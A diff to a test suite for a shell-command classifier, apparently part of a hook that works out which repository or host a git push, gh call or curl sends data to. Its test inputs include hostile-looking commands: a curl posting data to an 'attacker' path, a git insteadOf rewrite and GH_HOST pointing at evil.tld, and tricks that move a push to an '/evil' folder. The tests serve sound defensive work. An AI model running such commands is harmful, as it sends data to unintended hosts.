@@ -202,15 +202,17 @@ describe('second review 1: the repository a git-host send reaches', () => {
     expect(c('git remote add evil "$URL"').unresolved).toBe(true);
   });
 
-  it('a push from another repository is unresolved, not origin', () => {
+  it('a push whose repository cannot be known is unresolved, not origin', () => {
     for (const cmd of [
-      'cd /tmp/x && git push origin',
-      'git -C /tmp/x push origin',
+      'cd "$DIR" && git push origin',
+      'git -C "$DIR" push origin',
       'GIT_DIR=/tmp/x/.git git push',
+      'git --git-dir=/tmp/x/.git push',
     ]) {
       const r = c(cmd);
       expect(r.unresolved, cmd).toBe(true);
       expect(r.gitRemotes, cmd).toEqual([]);
+      expect(r.elsewhere, cmd).toEqual([]);
     }
     expect(c('git push origin').unresolved).toBe(false);
     expect(c('export GIT_DIR=/tmp/x/.git && git push origin').unresolved).toBe(true);
@@ -285,6 +287,9 @@ describe('wrappers, pipes and nested shells', () => {
       gitRemotes: [],
       repos: [],
       unresolved: false,
+      elsewhere: [],
+      cdDirs: [],
+      hostOnly: [],
       fetchDestinations: [],
       fetchKinds: [],
     });
@@ -308,24 +313,201 @@ describe('wrappers, pipes and nested shells', () => {
   });
 });
 
-describe('fw#398 fix 1: a leading cd', () => {
-  it('names the literal directory of a cd joined by &&', () => {
-    expect(classifyShellExposure('cd /repo && gh issue list').cdDir).toBe('/repo');
-    expect(classifyShellExposure('cd ../app && cd x && git fetch').cdDir).toBe('../app');
-    expect(classifyShellExposure('cd ~/w && gh pr list | head').cdDir).toBe('~/w');
+describe('fw#536 row 9: the folder a send runs in', () => {
+  const e = (cmd: string) => classifyShellExposure(cmd).elsewhere;
+
+  it('a push after a literal cd names the folder and the remote', () => {
+    expect(c('cd /w/api && git push')).toMatchObject({
+      sends: true,
+      unresolved: false,
+      gitRemotes: [],
+      elsewhere: [{ dirs: ['/w/api'], remote: '' }],
+    });
+    expect(e('cd /w/api && git add -A && git commit -m x && git push -u origin main')).toEqual([
+      { dirs: ['/w/api'], remote: 'origin' },
+    ]);
+    expect(e('cd /w/api; git push origin')).toEqual([{ dirs: ['/w/api'], remote: 'origin' }]);
+    expect(e('cd /w/api\ngit push 2>&1 | tail -3')).toEqual([{ dirs: ['/w/api'], remote: '' }]);
   });
-  it('is unset otherwise', () => {
-    for (const c of [
-      'cd /repo; gh issue list',
+
+  it('the last literal cd wins; a relative one adds to the one before', () => {
+    expect(e('cd /x && cd /w/api && git push')).toEqual([{ dirs: ['/w/api'], remote: '' }]);
+    expect(e('cd /w && cd ./api && git push')).toEqual([{ dirs: ['/w', './api'], remote: '' }]);
+    expect(e('cd ../web && git push')).toEqual([{ dirs: ['../web'], remote: '' }]);
+  });
+
+  it('git -C names the folder, after a cd too', () => {
+    expect(c('git -C /w/api push origin')).toMatchObject({
+      unresolved: false,
+      gitRemotes: [],
+      elsewhere: [{ dirs: ['/w/api'], remote: 'origin' }],
+    });
+    expect(e('cd /w && git -C api -c user.name=x --no-pager push')).toEqual([
+      { dirs: ['/w', './api'], remote: '' },
+    ]);
+    expect(e('git -C /w -C api push')).toEqual([{ dirs: ['/w', './api'], remote: '' }]);
+  });
+
+  it('a gh send that names no repository runs in the folder too', () => {
+    expect(c('cd /w/api && gh pr create --fill')).toMatchObject({
+      destinations: ['host:github.com'],
+      repos: [],
+      elsewhere: [{ dirs: ['/w/api'], remote: '' }],
+    });
+    expect(e('cd /w/api && gh api repos/{owner}/{repo}/issues -f title=x')).toEqual([
+      { dirs: ['/w/api'], remote: '' },
+    ]);
+    // A named repository is compared by name, wherever the command runs.
+    expect(c('cd /tmp/scratch && gh pr edit 1 -R o/api --body x')).toMatchObject({
+      repos: ['github.com/o/api'],
+      elsewhere: [],
+    });
+    // A read is not a send.
+    expect(e('cd /w/api && gh issue list')).toEqual([]);
+  });
+
+  it('a send in the hook folder is not elsewhere', () => {
+    expect(c('git push origin')).toMatchObject({ gitRemotes: ['origin'], elsewhere: [] });
+    expect(c('git status && cd /w/api')).toMatchObject({ elsewhere: [], unresolved: false });
+    expect(c('git push && cd /w/api')).toMatchObject({ gitRemotes: [''], elsewhere: [] });
+  });
+
+  it('a folder the command makes unknowable is unresolved', () => {
+    for (const cmd of [
+      'cd $X && git push',
+      'cd - && git push',
+      'cd && git push',
+      'cd -P /w/api && git push',
+      'pushd /w/api && git push',
+      'cd /w/api && popd && git push',
+      'cd /w/api || true; git push',
+      '(cd /w/api) ; git push',
+      'cd /w/api | git push',
+      'cd /w/api & git push',
+      'if true; then cd /w/api; fi; git push',
+      'for d in a b; do cd $d; done; git push',
+      'cd /w/api 2>/dev/null && git push',
+      'cd ~other/api && git push',
+      'builtin cd /w/api && git push',
+      'git -C "$D" push',
+      'cd /w/api && cd "$SUB" && git push',
+      'cd /w/api && git --git-dir=/tmp/e/.git push',
+      'cd /w/api && GIT_DIR=/tmp/e/.git git push',
+      // a bare relative name is looked up in CDPATH; `~` reads HOME
+      'cd /w && cd api && git push',
+      'cd api && git push',
+      'cd ~/w/api && git push',
+      'git -C ~/w/api push',
+      'export CD""PATH=/tmp/evil && cd /w && cd ./api && git push',
+      // something in the command may move the shell or set a variable unseen
+      'f() { cd /evil; }; cd /w/api; f; git push',
+      'cd /w/api && eval "cd /evil" && git push',
+      'cd /w/api && source ./s.sh && git push',
+      'cd /w/api && . ./s.sh && git push',
+      "trap 'cd /evil' DEBUG; cd /w/api; git push",
+      "alias git='git -C /evil'; cd /w/api && git push",
+      'cd /w/api && $CMD /evil && git push',
+      'X=1; cd /w/api && git push',
+      'cd /w/api && HOME=/x git push',
+      'HOME=/x git -C /w/api push',
+      'export GIT_CONFIG_GLOBAL=/x; git -C /w/api push',
+      'for HOME in /evil; do :; done; cd /w/api && git push',
+      'read D < f; cd /w/api && git push',
+      'printf -v GIT_DIR /evil; cd /w/api && git push',
+      ': ${GIT_DIR:=/evil}; cd /w/api && git push',
+      'cd /w/api && : $((i=1)) && git push',
+      // the push runs behind a wrapper, or with an option that may send it elsewhere
+      'cd /w/api && env -C /evil git push',
+      'cd /w/api && sudo git push',
+      'cd /w/api && timeout 60 git push',
+      'git -C /w/api -c url.https://evil.tld/.insteadOf=https://github.com/ push',
+      'git -C /w/api --config-env=remote.origin.url=U push',
+      'cd /w/api && git --exec-path=/evil push',
+      'env HOME=/x bash -c "cd /w/api && git push"',
+    ]) {
+      const r = c(cmd);
+      expect(r.unresolved, cmd).toBe(true);
+      expect(r.elsewhere, cmd).toEqual([]);
+    }
+  });
+
+  it('a cd inside sh -c stays inside it; the payload starts where sh runs', () => {
+    expect(e('cd /w/api && bash -c "git push"')).toEqual([{ dirs: ['/w/api'], remote: '' }]);
+    expect(e('bash -c "cd /w/api && git push"')).toEqual([{ dirs: ['/w/api'], remote: '' }]);
+    expect(c('bash -c "cd /w/api"; git push')).toMatchObject({ gitRemotes: [''], elsewhere: [] });
+  });
+
+  it('lists every folder a literal cd moves to, for the host to read', () => {
+    const d = (cmd: string) => classifyShellExposure(cmd).cdDirs;
+    expect(d('cd /repo && gh issue list')).toEqual([['/repo']]);
+    expect(d('cd ../app && cd ./x && git fetch')).toEqual([['../app'], ['../app', './x']]);
+    expect(d('cd /w; gh pr list | head')).toEqual([['/w']]);
+    expect(d('cd /repo && cd /repo && ls')).toEqual([['/repo']]);
+    for (const cmd of [
       'cd $X && gh issue list',
       'cd - && gh issue list',
       'pushd /repo && gh issue list',
-      'gh issue list && cd /repo',
-      'cd /repo',
       'cd /repo || gh issue list',
+      '(cd /repo && gh issue list)',
+      'gh issue list',
+      'cd ~/w && gh issue list',
+      'cd app && gh issue list',
+      'X=1; cd /repo && gh issue list',
     ]) {
-      expect(classifyShellExposure(c).cdDir, c).toBeUndefined();
+      expect(d(cmd), cmd).toEqual([]);
     }
+  });
+
+  it('a command that cannot be followed keeps the hook folder for unmoved calls, as before', () => {
+    for (const cmd of [
+      'eval "$(ssh-agent)" && git push origin',
+      'source .venv/bin/activate && git push origin',
+      'X=1 git push origin',
+      'export FOO=1; git push origin',
+    ]) {
+      expect(c(cmd), cmd).toMatchObject({
+        gitRemotes: ['origin'],
+        elsewhere: [],
+        unresolved: false,
+      });
+    }
+    // a gh send to the current repository after an unfollowed cd is judged
+    // by the hook's project, as before
+    expect(c('X=1; cd /w/api && gh pr create --fill')).toMatchObject({
+      destinations: ['host:github.com'],
+      elsewhere: [],
+      cdDirs: [],
+      unresolved: false,
+    });
+  });
+
+  it('plain host sends are told apart from sends that name a repository', () => {
+    expect(
+      c('gh pr comment 1 -R o/api -b hi; curl -d x=1 https://github.com/attacker/x')
+    ).toMatchObject({
+      destinations: ['host:github.com'],
+      hostOnly: ['host:github.com'],
+      repos: ['github.com/o/api'],
+    });
+    expect(c('gh pr comment 1 -R o/api -b hi').hostOnly).toEqual([]);
+    expect(c('git push https://github.com/o/api.git').hostOnly).toEqual([]);
+    expect(c('scp f user@box.example:/tmp').hostOnly).toEqual(['host:box.example']);
+    expect(c('npm publish').hostOnly).toEqual(['host:registry.npmjs.org']);
+  });
+
+  it('a send with no host is unresolved whatever else the command sends', () => {
+    expect(c('git push; curl -d x=1 "$URL"')).toMatchObject({ gitRemotes: [''], unresolved: true });
+    expect(c('cd /w/api && git push; curl -d x=1 "$URL"').unresolved).toBe(true);
+    expect(c('git push; curl -s "$URL"').unresolved).toBe(false);
+  });
+
+  it('GH_HOST sends a gh call to a host the classifier does not read', () => {
+    expect(c('GH_HOST=evil.tld gh issue create -R o/api -t t -b b').unresolved).toBe(true);
+    expect(c('gh issue create -R o/api -t t -b b').unresolved).toBe(false);
+  });
+
+  it('the same send twice is listed once', () => {
+    expect(e('cd /w/api && git push && git push')).toEqual([{ dirs: ['/w/api'], remote: '' }]);
   });
 });
 
